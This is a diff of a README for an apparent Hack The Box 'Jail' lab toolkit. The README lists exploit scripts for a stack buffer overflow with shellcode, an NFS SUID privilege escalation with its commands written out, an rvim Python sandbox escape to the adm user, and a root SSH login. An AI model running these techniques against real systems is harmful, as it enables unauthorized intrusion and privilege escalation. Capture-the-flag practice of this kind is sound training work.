@@ -1,32 +1,32 @@
-# 🏰 Jail Exploit Toolkit (`/autosolve/Jail_scripts`)
+# Jail Exploit Toolkit
 
-A modular exploit and automation toolkit developed for the **HackTheBox - Jail** machine (Linux / Insane).
+Scripts for the **Hack The Box - Jail** machine (Linux, Insane).
 
-Full technical writeup: [Jail - HackTheBox Machine Writeup](https://asbawy.com/writeups/htb-jail)
-
----
-
-## 📂 Toolkit Inventory
-
-| File | Language | Primary Function & Attack Vector |
-| :--- | :---: | :--- |
-| **[`breakout.py`](./breakout.py)** | `Python 3` | Two-stage 32-bit Linux x86 stack buffer overflow against the port 7411 daemon. Uses `USER` → `DEBUG` → `PASS` to leak stack pointer, overwrites return address at offset 28, and executes 27-byte `dup2(1,0)` + `execve("/bin//sh")` shellcode. |
-| **[`adm_pick.py`](./adm_pick.py)** | `Python 3` | PTY-driven `sudo -u adm /usr/bin/rvim` exploit that automates swap-file prompt detection, switches to normal mode, and executes the `:py import os; os.execl('/bin/sh', ...)` sandbox escape. |
-| **[`rvim_escape.py`](./rvim_escape.py)** | `Python 3` | Pwntools PTY wrapper executing arbitrary commands as `adm` via the sudo rvim embedded Python engine. |
-| **[`debug/diag2.py`](./debug/diag2.py)** | `Python 3` | Diagnostic tool verifying port 7411 stack buffer address persistence across multiple `fork()` children (proving ASLR stability). |
+Full writeup: [Jail](https://asbawy.com/writeups/htb-jail)
 
 ---
 
-## 🚀 Execution & Exploitation Workflow
+## The Scripts
+
+| File                                     |  Language  | Primary Function & Attack Vector                                                                                                                                                                                                                |
+| :--------------------------------------- | :--------: | :---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| **[`breakout.py`](./breakout.py)**       | `Python 3` | Two-stage 32-bit Linux x86 stack buffer overflow against the port 7411 daemon. Uses `USER` → `DEBUG` → `PASS` to leak stack pointer, overwrites return address at offset 28, and executes 27-byte `dup2(1,0)` + `execve("/bin//sh")` shellcode. |
+| **[`adm_pick.py`](./adm_pick.py)**       | `Python 3` | PTY-driven `sudo -u adm /usr/bin/rvim` exploit that automates swap-file prompt detection, switches to normal mode, and executes the `:py import os; os.execl('/bin/sh', ...)` sandbox escape.                                                   |
+| **[`rvim_escape.py`](./rvim_escape.py)** | `Python 3` | Pwntools PTY wrapper executing arbitrary commands as `adm` via the sudo rvim embedded Python engine.                                                                                                                                            |
+| **[`debug/`](./debug/)**                 | `Python 3` | Four small tests used while writing the exploit. `diag2.py` verifies port 7411 stack buffer address persistence across multiple `fork()` children (proving ASLR stability).                                                                     |
+
+---
+
+## The Attack, Step by Step
 
 ### Phase 1: Port 7411 Buffer Overflow (nobody shell)
 
 ```bash
 # Interactive remote shell
-python3 breakout.py 10.129.63.36
+python3 breakout.py <TARGET_IP>
 
 # Or single command execution
-python3 breakout.py 10.129.63.36 --cmd "id; uname -a"
+python3 breakout.py <TARGET_IP> --cmd "id; uname -a"
 ```
 
 ### Phase 2: NFS `no_all_squash` SUID Binary (nobody → frank)
@@ -35,7 +35,7 @@ Mount the remote `/var/nfsshare` on Kali, compile a static SUID binary as local 
 
 ```bash
 # On Kali (UID 1000):
-sudo mount -t nfs 10.129.63.36:/var/nfsshare /mnt/nfsshare
+sudo mount -t nfs <TARGET_IP>:/var/nfsshare /mnt/nfsshare
 gcc -static -o /tmp/frankish frankish.c
 cp /tmp/frankish /mnt/nfsshare/frankish
 chmod 4777 /mnt/nfsshare/frankish
@@ -46,8 +46,9 @@ chmod 4777 /mnt/nfsshare/frankish
 
 ### Phase 3: Restricted Vim Python Escape (frank → adm)
 
+Set `USER_HOST` and `KEY` (the path of your SSH key) at the top of `adm_pick.py` first. The script logs in over SSH as `frank`:
+
 ```bash
-# Execute command as adm via automated PTY handler
 python3 adm_pick.py "id; ls -la /var/adm"
 ```
 
@@ -72,12 +73,12 @@ chmod 600 root_key.pem
 ssh -i root_key.pem \
     -o HostKeyAlgorithms=+ssh-rsa \
     -o PubkeyAcceptedAlgorithms=+ssh-rsa \
-    root@10.129.63.36
+    root@<TARGET_IP>
 ```
 
 ---
 
-## 🛠️ Requirements & Dependencies
+## What to Install
 
 ```bash
 pip3 install pwntools
